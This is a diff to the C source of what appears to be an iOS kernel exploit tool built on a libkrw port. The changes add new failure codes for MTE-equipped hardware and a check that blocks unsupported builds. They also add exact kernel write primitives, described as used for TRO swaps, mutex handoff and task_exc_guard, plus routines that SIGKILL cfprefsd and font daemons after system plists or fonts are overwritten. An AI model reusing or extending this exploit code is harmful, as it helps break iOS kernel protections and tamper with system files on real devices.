@@ -27,6 +27,7 @@
 #include <sys/uio.h>
 #include <sys/utsname.h>
 #include <sys/sysctl.h>
+#include <signal.h>
 #include <sys/socket.h>
 #include <netinet/in.h>
 #include <netinet/icmp6.h>
@@ -1394,6 +1395,12 @@ int ds_run(void) {
     krw_clear_cancel();
     g_max_progress = 0.0;
     ds_progresssafe(0.0);
+    if (!lara_profile_ready()) {
+        ds_status("Unsupported device or iOS build: no signed profile available");
+        pe_log("blocked: no valid signed profile for this device/build (fail-closed)");
+        ds_progresssafe(1.0);
+        return -2;
+    }
     ds_status("Starting exploit");
     pe_log("starting libkrw port (data-only KRW; kcall/RemoteCall disabled)");
     krw_set_progress_callback(ds_krw_progress);
@@ -1424,7 +1431,7 @@ int ds_run(void) {
         if (result == 0) break;
         if (result == -99) break;
         pe_log("libkrw krw_init failed: %d (attempt %d/%d)", result, attempt, maxAttempts);
-        if (result == -12 || result == -13 || result == -2 || result == -3 || result == -6) break;
+        if (result == -12 || result == -13 || result == -14 || result == -15 || result == -2 || result == -3 || result == -6) break;
     }
     if (result == 0 && krw_cancel_requested()) {
         pe_log("libkrw init cancelled by lifecycle teardown");
@@ -1434,6 +1441,8 @@ int ds_run(void) {
     if (result != 0) {
         if (result == -99) ds_status("Cancelled");
         else if (result == -13) ds_status("No KASLR leak trigger on this iOS build — seed/cache required");
+        else if (result == -14) ds_status("MTE hardware: socket carrier required (ANE fallback refused) — see log");
+        else if (result == -15) ds_status("Profile/template invariant validation failed — see log");
         else if (result == -12) ds_status("Leak trigger unavailable — see log");
         else if (result == -7) ds_status("Slide pin failed — see log");
         else ds_status("Exploit initialization failed — see log");
@@ -2037,6 +2046,30 @@ void ds_smartio_probe(void) {
 
 int ds_krw_load_count(void) { return krw_load_count(); }
 
+int ds_hw_mte_enabled(void) {
+    int v = 0; size_t sz = sizeof(v);
+    if (sysctlbyname("hw.optional.arm.FEAT_MTE2", &v, &sz, NULL, 0) == 0 && v) return 1;
+    v = 0; sz = sizeof(v);
+    if (sysctlbyname("hw.optional.arm.FEAT_MTE", &v, &sz, NULL, 0) == 0 && v) return 1;
+    return 0;
+}
+
+int ds_mte_carrier_only(void) {
+    return krw_mte_carrier_only();
+}
+
+int ds_mte_degraded_mode(void) {
+    return krw_mte_degraded_mode();
+}
+
+void ds_suspend_carrier(void) {
+    krw_suspend_carrier();
+}
+
+int ds_resume_carrier(void) {
+    return krw_resume_carrier();
+}
+
 bool ds_is_ready(void) {
     return g_ds_ready;
 }
@@ -2102,6 +2135,17 @@ bool ds_kwrite64_checked(uint64_t address, uint64_t value) {
         usleep(500);
     }
     return false;
+}
+
+bool ds_kwrite64_exact(uint64_t address, uint64_t value) {
+    // Exact/no-readback write for TRO-swap helper stacks, mutex handoff,
+    // thread options and task_exc_guard.  The socket carrier's baseline
+    // read/readback path can hang on a blocked helper's ownerless mutex.
+    return kwrite64_exact(address, value) == 0;
+}
+
+void ds_kwrite32_exact(uint64_t address, uint32_t value) {
+    (void)kwrite32_exact(address, value);
 }
 
 void ds_kwrite64(uint64_t address, uint64_t value) {
@@ -2254,6 +2298,68 @@ uint64_t ds_get_our_proc(void) {
 
 uint64_t ds_get_our_task(void) {
     return our_task;
+}
+
+// Drop cfprefsd's in-memory cache after a preference plist is overwritten so
+// the daemon reloads the file from disk instead of flushing stale values back
+// over it on respring/reboot.
+void lara_flush_cfprefsd(void) {
+    int mib[3] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL };
+    size_t size = 0;
+    if (sysctl(mib, 3, NULL, &size, NULL, 0) != 0 || size == 0) return;
+    struct kinfo_proc *procs = malloc(size);
+    if (!procs) return;
+    if (sysctl(mib, 3, procs, &size, NULL, 0) != 0) {
+        free(procs);
+        return;
+    }
+    int count = (int)(size / sizeof(struct kinfo_proc));
+    int killed = 0;
+    for (int i = 0; i < count; i++) {
+        char pname[64] = {0};
+        proc_name(procs[i].kp_proc.p_pid, pname, sizeof(pname));
+        if (strcasecmp(pname, "cfprefsd") == 0) {
+            if (kill(procs[i].kp_proc.p_pid, SIGKILL) == 0) killed++;
+        }
+    }
+    free(procs);
+    printf("[LiquidGlass] cfprefsd cache reset killed=%d\n", killed);
+    fflush(stdout);
+    usleep(150000);
+}
+
+// Ask the system font daemons to reload font files after a font overwrite or
+// restore.  Best-effort: only processes present in the kernel process list are
+// signalled; a missing daemon is not an error.
+void lara_flush_font_caches(void) {
+    int mib[3] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL };
+    size_t size = 0;
+    if (sysctl(mib, 3, NULL, &size, NULL, 0) != 0 || size == 0) return;
+    struct kinfo_proc *procs = malloc(size);
+    if (!procs) return;
+    if (sysctl(mib, 3, procs, &size, NULL, 0) != 0) {
+        free(procs);
+        return;
+    }
+    int count = (int)(size / sizeof(struct kinfo_proc));
+    int killed = 0;
+    for (int i = 0; i < count; i++) {
+        char pname[64] = {0};
+        proc_name(procs[i].kp_proc.p_pid, pname, sizeof(pname));
+        if (strcasecmp(pname, "fontd") == 0 ||
+            strcasecmp(pname, "fontservicesd") == 0 ||
+            strcasecmp(pname, "fontd2") == 0) {
+            if (kill(procs[i].kp_proc.p_pid, SIGKILL) == 0) killed++;
+        }
+    }
+    free(procs);
+    printf("[Fonts] font cache reset killed=%d\n", killed);
+    fflush(stdout);
+    usleep(100000);
+}
+
+bool ds_is_mapped(uint64_t address) {
+    return krw_is_mapped(address) != 0;
 }
 
 bool ds_isvalid(uint64_t value) {
